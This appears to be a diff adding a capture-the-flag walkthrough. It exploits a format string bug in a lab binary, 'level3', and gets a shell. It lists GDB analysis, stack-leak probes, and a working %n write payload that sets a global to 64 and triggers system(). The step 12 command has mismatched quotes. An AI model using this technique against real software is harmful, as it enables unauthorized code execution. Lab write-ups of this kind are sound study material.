@@ -1,0 +1,34 @@
+1. Ran `./level3` with input `coucou` → program printed the input back.
+2. Started GDB with `gdb level3`.
+3. Ran `disas main` → saw `main` only calls a function `v`.
+4. Ran `disas v` → found `fgets()` reading input, followed by `printf(buffer)`
+   called with no format string (user input used directly as the format),
+   and a check comparing a global variable against `0x40` (64) before calling
+   `system()`.
+5. Ran `info variables` → identified the global variable at `0x804988c` as `m`.
+6. Tested `echo "%s" | ./level3` → got a segfault (printf tried to dereference
+   a garbage stack value as a pointer).
+7. Tested `echo "%x %x %x %x" | ./level3` → safely leaked stack values in hex,
+   confirming the format string vulnerability.
+8. Tested `echo "BBBB %x %x %x %x %x %x" | ./level3` → found `"BBBB"`
+   (`0x42424242`) appearing at the 4th `%x` position, meaning the input buffer
+   sits at argument position 4 on the stack.
+9. Tested `python -c "print '\x8c\x98\x04\x08'+'%x %x %x %x'" | ./level3` →
+   confirmed the address of `m` (`0x0804988c`, little-endian) lands correctly
+   at position 4.
+10. Used `%n` to write instead of read: `python -c "print '\x8c\x98\x04\x08'+'%x %x %x %n'" | ./level3`
+    → writes the number of bytes output so far (4, from the address) to `m`.
+11. Simplified using positional format: `python -c "print '\x8c\x98\x04\x08'+'%4$n'" | ./level3`
+    → directly targets argument 4, skipping the extra `%x`s.
+12. Added padding to control the written value: needed `m` to equal `64`, so
+    added `60` extra bytes (64 - 4 already output):
+    ```
+    python -c 'print "\x8c\x98\x04\x08'+"B"*60+"%4$n"' | ./level3
+    ```
+    → output ended with `"Wait what?!"`, confirming `m` was set to `64` and
+    `system()` executed.
+13. Ran the final exploit while keeping stdin open for the shell:
+    ```
+    (python -c 'print "\x8c\x98\x04\x08"+"B"*60+"%4$n"'; cat -) | ./level3
+    ```
+14. Got a shell, checked with `whoami` → confirmed `level4`.
